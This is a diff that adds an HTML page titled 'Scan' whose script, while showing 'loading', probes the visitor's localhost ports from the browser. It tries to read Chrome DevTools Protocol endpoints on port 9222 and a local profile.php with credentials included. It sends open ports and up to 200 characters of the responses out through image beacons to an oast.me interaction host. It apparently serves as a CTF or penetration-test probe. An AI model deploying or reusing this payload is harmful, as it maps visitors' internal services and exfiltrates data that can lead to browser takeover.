@@ -1,0 +1,19 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Scan</title></head>
+<body>
+<h2>loading</h2>
+<script>
+var DOM = "dcob7lnqg4g2375n4ij0339wtt711csbk.oast.me";
+function b(x){ (new Image()).src = "http://"+DOM+"/b_"+encodeURIComponent(x); }
+var ports = [80,443,3000,3001,4000,4444,5000,5001,7000,8000,8001,8080,8081,8082,8888,9000,9001,9090,9222,9223,50000,5555,1337];
+ports.forEach(function(p){
+  fetch("http://127.0.0.1:"+p+"/", {mode:"no-cors"}).then(function(){ b("open_"+p); }).catch(function(){});
+});
+// try CDP json with cors
+fetch("http://127.0.0.1:9222/json", {mode:"cors"}).then(function(r){ return r.text(); }).then(function(t){ b("cdp9222_"+t.slice(0,200)); }).catch(function(e){ b("cdp_err"); });
+fetch("http://127.0.0.1:9222/json/version", {mode:"cors"}).then(function(r){ return r.text(); }).then(function(t){ b("cdpver_"+t.slice(0,200)); }).catch(function(){});
+// try reading app profile cross-origin (CORS check)
+fetch("http://127.0.0.1/profile.php", {mode:"cors", credentials:"include"}).then(function(r){ return r.text(); }).then(function(t){ b("appcors_"+t.length); }).catch(function(){ b("appcors_blocked"); });
+b("done");
+</script>
+</body></html>
